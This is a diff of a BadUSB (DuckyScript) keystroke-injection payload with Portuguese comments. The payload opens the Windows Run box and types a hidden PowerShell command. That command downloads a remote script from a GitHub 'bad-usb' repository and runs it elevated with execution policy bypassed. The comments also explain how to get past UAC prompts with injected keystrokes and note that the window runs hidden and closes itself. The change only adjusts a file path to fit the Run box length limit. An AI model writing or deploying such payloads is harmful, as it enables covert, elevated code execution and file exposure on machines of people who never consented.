@@ -15,11 +15,11 @@ REM  UAC: neste PC nao aparece prompt (elevacao automatica).
 REM  Em PCs com UAC, acrescente DELAY 2500 + ALT s (pt-BR) ou
 REM  ALT y (en-US) depois do ENTER.
 REM
-REM  Comando: 233 caracteres (limite do Win+R: ~259)
+REM  Comando: 241 caracteres (limite do Win+R: ~259)
 REM  A janela elevada roda oculta e fecha sozinha ao terminar.
 REM ============================================================
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -w hidden -c "iwr -useb https://github.com/gui-bsx/bad-usb/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1 -OutFile $env:PUBLIC\a.ps1; if($?){saps powershell '-w h -NoP -ep Bypass -File $env:PUBLIC\a.ps1' -Verb RunAs}"
+STRING powershell -w hidden -c "iwr -useb https://github.com/gui-bsx/bad-usb/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1 -OutFile C:\Users\Public\a.ps1; if($?){saps powershell '-w h -NoP -ep Bypass -File C:\Users\Public\a.ps1' -Verb RunAs}"
 ENTER
